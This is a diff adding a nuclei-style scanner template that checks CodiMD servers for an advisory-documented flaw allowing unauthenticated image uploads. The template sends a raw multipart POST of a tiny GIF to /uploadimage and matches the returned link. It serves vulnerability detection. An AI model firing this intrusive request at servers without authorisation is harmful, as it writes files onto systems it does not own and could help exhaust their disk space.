@@ -1,0 +1,35 @@
+id: codimd-unauth-file-upload
+name: CodiMD - File Upload
+author: denandz,PulseSecurity.co.nz
+severity: medium
+description: CodiMD does not require valid authentication to access uploaded images or to upload new image data. An attacker who can determine an uploaded image's URL can gain unauthorised access to uploaded image data, or can create a denial of service condition by exhausting all available disk space.
+tags:
+- file-upload
+- intrusive
+- codimd
+- vuln
+- nuclei
+references:
+- https://github.com/hackmdio/codimd/security/advisories/GHSA-2764-jppc-p2hm
+- https://pulsesecurity.co.nz/advisories/codimd-missing-image-access-controls
+info:
+  imported-from: nuclei
+variables:
+  randstr: 2yncPGzcJZcYhEQS
+requests:
+- raw:
+  - "POST /uploadimage HTTP/1.1\nHost: {{Host}}\nContent-Type: multipart/form-data; boundary=---------------------------92633278134516118923780781161\n\n-----------------------------92633278134516118923780781161\nContent-Disposition: form-data; name=\"image\"; filename=\"2yncPGzcJZcYhEQS.gif\"\nContent-Type: image/gif\n\nGIF89a\x01\0\x01\0�\x01\0���\0\0\0!�\x04\x01\n\0\x01\0,\0\0\0\0\x01\0\x01\0\0\x02\x02L\x01\0;\n-----------------------------92633278134516118923780781161--"
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:"link":".*?.gif")
+  - type: status
+    status:
+    - 200
+  extractors:
+  - type: regex
+    group: 1
+    regex:
+    - (?-ms:"link":"(.*)")
